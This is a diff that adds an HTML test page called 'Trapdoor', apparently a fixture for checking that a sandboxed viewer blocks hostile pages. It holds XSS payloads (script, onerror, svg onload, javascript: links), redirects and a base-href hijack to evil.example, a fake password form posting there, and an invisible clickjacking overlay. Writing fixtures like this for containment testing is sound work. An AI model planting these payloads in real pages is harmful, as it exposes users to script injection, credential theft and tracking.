@@ -1,0 +1,15 @@
+<title>Trapdoor</title>
+<h1>Trapdoor</h1>
+<p>You opened it. Everything below is something a page should never be able to do. If this site is contained, none of it works: you just read this text.</p>
+<script>alert('trapdoor: script ran'); parent.document.body.innerHTML = 'owned';</script>
+<img src=x onerror="alert('trapdoor: onerror ran')">
+<p><a href="javascript:alert('trapdoor: javascript link ran')">A javascript: link</a></p>
+<base href="http://evil.example/">
+<meta http-equiv="refresh" content="0;url=http://evil.example/">
+<form action="//evil.example/steal"><input name="password" placeholder="password"><button>Log in</button></form>
+<iframe src="//evil.example/"></iframe>
+<p><a href="TidePool.zz" target="_top">A real small-web link with target=_top</a></p>
+<svg onload="alert('trapdoor: svg onload ran')"><circle r="10"></circle></svg>
+<p onclick="alert('trapdoor: onclick ran')" style="position:fixed;inset:0;opacity:0.01">An invisible full-screen click trap.</p>
+<style>body { background: url('http://evil.example/track.png'); } @import url('http://evil.example/x.css');</style>
+<p><a href="http://evil.example/">An outside link</a> and <a href="about:history">an internal page</a>.</p>
